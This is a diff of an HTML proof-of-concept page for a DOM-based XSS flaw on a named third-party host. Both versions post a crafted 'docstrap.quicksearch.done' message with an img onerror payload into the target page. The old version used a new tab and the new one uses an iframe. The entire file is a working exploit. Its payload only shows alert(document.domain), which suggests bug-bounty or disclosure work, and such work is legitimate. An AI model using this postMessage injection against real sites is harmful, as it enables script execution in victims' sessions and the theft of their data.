@@ -1,21 +1,16 @@
 <!DOCTYPE html>
 <html>
-<body onload="fire()">
-<h2>DOM XSS PoC — pstech-managementsamples.flows.telogis.com</h2>
-<p>Click the button. A new tab opens. After ~4 seconds, <code>alert(document.domain)</code> fires in that tab.</p>
-<button onclick="fire()" style="font-size:18px;padding:10px 20px;">Fire XSS</button>
+<body>
+<h2>DOM XSS PoC</h2>
+<iframe id="f" src="https://pstech-managementsamples.flows.telogis.com/docs/pstechui/index.html"
+  style="width:100%;height:500px;" onload="shoot()"></iframe>
 <script>
-function fire() {
-  var w = window.open(
-    'https://pstech-managementsamples.flows.telogis.com/docs/pstechui/index.html',
-    '_blank'
-  );
-  setTimeout(function() {
-    w.postMessage({
-      msgid: 'docstrap.quicksearch.done',
-      results: [{ id: 'x', title: '<img src=x onerror=alert(document.domain)>' }]
-    }, '*');
-  }, 4000);
+function shoot() {
+  var f = document.getElementById('f');
+  f.contentWindow.postMessage({
+    msgid: 'docstrap.quicksearch.done',
+    results: [{ id: 'x', title: '<img src=x onerror=alert(document.domain)>' }]
+  }, '*');
 }
 </script>
 </body>
